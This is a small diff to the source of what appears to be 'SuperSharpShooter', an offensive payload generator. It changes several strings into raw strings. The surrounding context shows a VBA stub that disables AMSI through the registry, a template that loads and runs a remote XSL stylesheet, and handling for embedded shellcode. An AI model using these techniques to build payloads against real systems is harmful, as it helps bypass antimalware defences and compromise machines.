@@ -49,10 +49,10 @@ def ret_good_arb(arb,st):
 
 
 class SuperSharpShooter:
-	banner = f"""
+	banner = rf"""
              _____ __                    _____ __                __
             / ___// /_  ____ __________ / ___// /_  ____  ____  / /____  _____
-            \__ \/ __ \/ __ `/ ___/ __ \\\\__ \/ __ \/ __ \/ __ \/ __/ _ \/ ___/
+            \__ \/ __ \/ __ `/ ___/ __ \\__ \/ __ \/ __ \/ __ \/ __/ _ \/ ___/
            ___/ / / / / /_/ / /  / /_/ /__/ / / / / /_/ / /_/ / /_/  __/ /
      {BRED}SUPER{RESET}/____/_/ /_/\__,_/_/  / .___/____/_/ /_/\____/\____/\__/\___/_/
                               /_/
@@ -248,7 +248,7 @@ class SuperSharpShooter:
 	xsl.Load "%s"
 	XML.transformNode xsl""" % (x.args.awlurl)
 
-		x.macro_amsi_stub = """	regpath = "HKCU\Software\Microsoft\Windows Script\Settings\AmsiEnable"
+		x.macro_amsi_stub = r"""	regpath = "HKCU\Software\Microsoft\Windows Script\Settings\AmsiEnable"
 	Set oWSS = GetObject("new:72C24DD5-D70A-438B-8A42-98424B88AFB8")
 	e = 0
 	On Error Resume Next
@@ -427,7 +427,7 @@ End Sub"""
 					x.shellcode = []
 
 					x.sc = x.read_file(x.args.shellcode_file)
-					x.sc = re.sub('(byte\[\] buf.*{|};|\\n)','',x.sc)
+					x.sc = re.sub(r'(byte\[\] buf.*{|};|\n)','',x.sc)
 					x.shellcode.append(x.sc)
 
 					x.shellcode = "\n".join(x.shellcode)
